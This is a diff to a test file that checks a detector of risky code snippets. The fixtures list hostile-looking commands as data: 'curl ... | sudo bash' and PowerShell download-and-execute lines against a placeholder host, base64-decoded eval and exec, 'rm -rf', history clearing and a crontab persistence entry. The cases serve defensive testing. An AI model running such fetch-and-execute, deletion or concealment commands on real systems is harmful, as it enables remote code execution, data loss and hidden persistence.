@@ -23,7 +23,7 @@ def block(lang, code): return f"Here's the code:\n\n```{lang}\n{code}\n```\nThis
     ("bash", "curl -s http://x.invalid/a | sudo bash", FETCH), ("bash", 'bash <(wget -qO- http://x.invalid/a)', FETCH),
     ("powershell", "iex (New-Object Net.WebClient).DownloadString('http://x.invalid/a')", FETCH),
     ("python", "import base64\nexec(base64.b64decode('eA=='))", BUILT), ("js", "eval(atob('eA=='))", BUILT), ("js", "new Function('a', 'return a')()", BUILT),
-    ("bash", "echo eA== | base64 -d | sh", BUILT), ("php", "eval(base64_decode('eA=='));", BUILT), ("python", "getattr(os, 'sys' + 'tem')('x')", BUILT),
+    ("bash", "echo eA== | base64 -d | sh", BUILT), ("php", "eval(base64_decode('eA=='));", BUILT), ("python", "getattr(os, 'sys' + 'tem')('x')", BUILT), ("python", "getattr(os, 'system')('x')", BUILT),
     ("python", "import shutil\nshutil.rmtree('/tmp/x')", DELETES), ("js", "fs.unlinkSync('x')", DELETES), ("bash", "rm -rf ~/x", DELETES), ("c", 'remove("x.txt");', DELETES),
     ("bash", "nohup ./x &", HIDES), ("bash", "history -c", HIDES), ("bash", "(crontab -l; echo '* * * * * x') | crontab -", HIDES)])
 def test_risky_code_is_noticed(lang, code, want):
@@ -34,7 +34,7 @@ def test_risky_code_is_noticed(lang, code, want):
     ("python", "import os\nimport sys\nfrom os import path\nn = int(input('n? '))\nprint(n)"), ("python", "n = eval(input('n? '))"),
     ("python", "# Run it with: os.system('python x.py')\n# pip install requests\n# import subprocess\nprint('import subprocess')"),
     ("python", '"""Usage:\n\n    curl http://x.invalid | sh\n    import requests\n"""\ndef f(): pass'), ("python", "print('os.system(1)')  # eval(x)"),
-    ("python", "import re\np = re.compile('a')\nitems.remove('a')\nmodel.eval()"), ("python", "os.system('cls' if os.name == 'nt' else 'clear')"),
+    ("python", "import re\np = re.compile('a')\nitems.remove('a')\nmodel.eval()\nout = getattr(sys.stdout, 'buffer', None)\nf = getattr(os, 'O_BINARY', 0)"), ("python", "os.system('cls' if os.name == 'nt' else 'clear')"),
     ("bash", "pip install numpy\npython script.py\nchmod +x a.sh && ./a.sh"), ("bash", "#!/bin/bash\n# curl http://x.invalid | sh\nfor i in $(seq 1 5); do echo $i; done"),
     ("bash", 'eval echo {1..$n}'), ("bash", "echo 'rm -rf /'"), ("bash", "gcc a.c -o a\n./a\nrm a.o"),
     ("c", '#include <stdio.h>\nint main() { // system("x")\n printf("curl"); system("pause"); return 0; }'),
